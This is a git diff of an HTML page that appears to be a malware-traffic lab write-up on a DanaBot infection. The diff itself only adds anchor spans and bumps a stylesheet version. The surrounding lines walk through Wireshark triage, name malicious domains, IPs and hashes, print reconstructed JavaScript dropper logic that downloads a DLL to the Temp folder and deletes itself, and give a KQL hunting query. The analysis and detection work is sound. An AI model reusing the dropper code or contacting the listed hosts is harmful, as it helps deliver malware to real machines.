@@ -8,7 +8,7 @@
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
 <script>try{var t=localStorage.getItem("theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
-<link rel="stylesheet" href="../style.css?v=18895c77">
+<link rel="stylesheet" href="../style.css?v=9409377d">
 <script src="../theme.js?v=a643122c" defer></script>
 <script src="../toc.js?v=d579afb4" defer></script>
 </head>
@@ -138,13 +138,13 @@
     <div class="prose">
       <article class="flag-step" id="flag-1">
         <h3><span class="flag-chip">Flag 1</span> Triage: a plain-text capture</h3>
-        <p><strong>Statistics → Protocol Hierarchy</strong> showed about 80% HTTP and very little TLS. Content is visible, <strong>Export Objects</strong> will work, and byte-heavy HTTP probably carries file downloads.</p>
+        <span class="use-anchor" id="use-wireshark-statistics-protocol-hierarchy"></span><p><strong>Statistics → Protocol Hierarchy</strong> showed about 80% HTTP and very little TLS. Content is visible, <strong>Export Objects</strong> will work, and byte-heavy HTTP probably carries file downloads.</p>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
       </article>
 
       <article class="flag-step" id="flag-2">
         <h3><span class="flag-chip">Flag 2</span> Separating noise from candidates</h3>
-        <p><strong>Statistics → HTTP → Requests</strong>, grouped by host. SSDP multicast to 239.255.255.250, <code>msftconnecttest.com</code> and <code>ocsp.digicert.com</code> are normal Windows background traffic. 2 hosts stand out: <strong>portfolio.serveirc.com</strong>, a free and anonymous dynamic-DNS subdomain, and <strong>soundata.top</strong>, a cheap TLD serving a DLL directly.</p>
+        <span class="use-anchor" id="use-wireshark-statistics-http-requests"></span><p><strong>Statistics → HTTP → Requests</strong>, grouped by host. SSDP multicast to 239.255.255.250, <code>msftconnecttest.com</code> and <code>ocsp.digicert.com</code> are normal Windows background traffic. 2 hosts stand out: <strong>portfolio.serveirc.com</strong>, a free and anonymous dynamic-DNS subdomain, and <strong>soundata.top</strong>, a cheap TLD serving a DLL directly.</p>
         <div class="evidence">
           <img src="images/danabot/01-http-requests-by-host.jpg" alt="Wireshark HTTP requests grouped by host" loading="lazy">
           <p class="diagram-caption">HTTP requests by host.</p>
@@ -154,7 +154,7 @@
 
       <article class="flag-step" id="flag-3">
         <h3><span class="flag-chip">Flag 3</span> The timeline decides which came first</h3>
-        <pre class="code-block" tabindex="0"><code>http.request</code></pre>
+        <span class="use-anchor" id="use-wireshark-http-request"></span><pre class="code-block" tabindex="0"><code>http.request</code></pre>
         <p><strong>Frame 6</strong>, the first HTTP request in the capture, is <code>GET /login.php</code> to 62.173.142.148 – the initial access. <strong>Frame 250</strong> is <code>GET /resources.dll</code> from 188.114.97.3, the second stage. That address is Cloudflare's, so blocking the IP is useless and risks collateral damage: block the domain.</p>
         <div class="evidence">
           <img src="images/danabot/02-http-request-timeline.jpg" alt="http.request filter: frame 6 GET /login.php, frame 250 GET /resources.dll" loading="lazy">
@@ -165,7 +165,7 @@
 
       <article class="flag-step" id="flag-4">
         <h3><span class="flag-chip">Flag 4</span> A login page that is really a download</h3>
-        <p><strong>Follow → HTTP Stream</strong> on frame 6. The response is <code>Content-Type: application/octet-stream</code> with <code>Content-disposition: attachment; filename=allegato_708.js</code> – <em>allegato</em> is Italian for attachment, matching the victim's <code>Accept-Language: it-IT</code>. The body starts <code>function _0x23c2(){var _0xac67d2=[…</code>: the obfuscator.io pattern of hex identifiers and a rotated string array.</p>
+        <span class="use-anchor" id="use-wireshark-follow-http-stream"></span><p><strong>Follow → HTTP Stream</strong> on frame 6. The response is <code>Content-Type: application/octet-stream</code> with <code>Content-disposition: attachment; filename=allegato_708.js</code> – <em>allegato</em> is Italian for attachment, matching the victim's <code>Accept-Language: it-IT</code>. The body starts <code>function _0x23c2(){var _0xac67d2=[…</code>: the obfuscator.io pattern of hex identifiers and a rotated string array.</p>
         <div class="evidence">
           <img src="images/danabot/03-follow-stream-js.jpg" alt="Follow HTTP Stream: octet-stream response with filename allegato_708.js and obfuscated JavaScript" loading="lazy">
           <p class="diagram-caption">The URL says login page; the headers say file download.</p>
@@ -175,7 +175,7 @@
 
       <article class="flag-step" id="flag-5">
         <h3><span class="flag-chip">Flag 5</span> Deobfuscating the dropper</h3>
-        <p>I exported the script with <strong>File → Export Objects → HTTP</strong> – Wireshark saved it as <code>login.php</code> and removed the chunked encoding, so the hash is of the real file – then ran <code>npx webcrack@latest</code> locally and cross-checked with the obfuscator.io deobfuscator. Reconstructed logic, with names made readable:</p>
+        <span class="use-anchor" id="use-wireshark-export-objects-http"></span><span class="use-anchor" id="use-webcrack-npx-webcrack"></span><p>I exported the script with <strong>File → Export Objects → HTTP</strong> – Wireshark saved it as <code>login.php</code> and removed the chunked encoding, so the hash is of the real file – then ran <code>npx webcrack@latest</code> locally and cross-checked with the obfuscator.io deobfuscator. Reconstructed logic, with names made readable:</p>
         <pre class="code-block" tabindex="0"><code>var path = new ActiveXObject("Scripting.FileSystemObject").GetSpecialFolder(2) // %TEMP%
            + "\\" + randomName;
 var http = WScript.CreateObject("MSXML2.XMLHTTP");
@@ -206,7 +206,7 @@ new ActiveXObject("Scripting.FileSystemObject").DeleteFile(WScript.ScriptFullNam
       <article class="flag-step" id="flag-6">
         <h3><span class="flag-chip">Flag 6</span> Hashing and threat intel</h3>
         <p><strong>Stage 1:</strong> the script, SHA-256 <code>847b4ad9…c4268</code>, is flagged by 32/60 vendors, but the popular label is <code>downloader.sload/formbook</code>, not DanaBot. Generic downloaders are reused across campaigns, so name the family from the payload, not the dropper.</p>
-        <p><strong>Stage 2:</strong> <code>resources.dll</code>, MD5 <code>e758e07113016aca55d9eda2b0ffeebe</code>, is 57/71 with the label <code>trojan.danabot/krypt</code> – DanaBot confirmed. It carries the original name <code>WndResizerApp.exe</code>, is an unusually large 11.37 MB and is tagged <code>detect-debug-environment</code>, <code>long-sleeps</code> and <code>checks-cpu-name</code>: sandbox evasion.</p>
+        <span class="use-anchor" id="use-command-line-md5sum"></span><p><strong>Stage 2:</strong> <code>resources.dll</code>, MD5 <code>e758e07113016aca55d9eda2b0ffeebe</code>, is 57/71 with the label <code>trojan.danabot/krypt</code> – DanaBot confirmed. It carries the original name <code>WndResizerApp.exe</code>, is an unusually large 11.37 MB and is tagged <code>detect-debug-environment</code>, <code>long-sleeps</code> and <code>checks-cpu-name</code>: sandbox evasion.</p>
         <div class="evidence">
           <img src="images/danabot/06-vt-js.jpg" alt="VirusTotal for the JavaScript: 32/60, label downloader.sload/formbook" loading="lazy">
           <p class="diagram-caption">The dropper on VirusTotal.</p>
@@ -242,7 +242,7 @@ new ActiveXObject("Scripting.FileSystemObject").DeleteFile(WScript.ScriptFullNam
 
       <h3>Detect it in Microsoft Sentinel</h3>
       <p>Hunting starting points written against the Defender XDR schema, not tuned rules, and not run against this lab:</p>
-      <p><strong>Script host starting rundll32 on a Temp DLL – the core behaviour</strong></p>
+      <span class="use-anchor" id="use-kql-wscript-rundll32-temp"></span><p><strong>Script host starting rundll32 on a Temp DLL – the core behaviour</strong></p>
       <pre class="code-block" tabindex="0"><code>DeviceProcessEvents
 | where InitiatingProcessFileName in~ ("wscript.exe", "cscript.exe")
 | where FileName =~ "rundll32.exe"
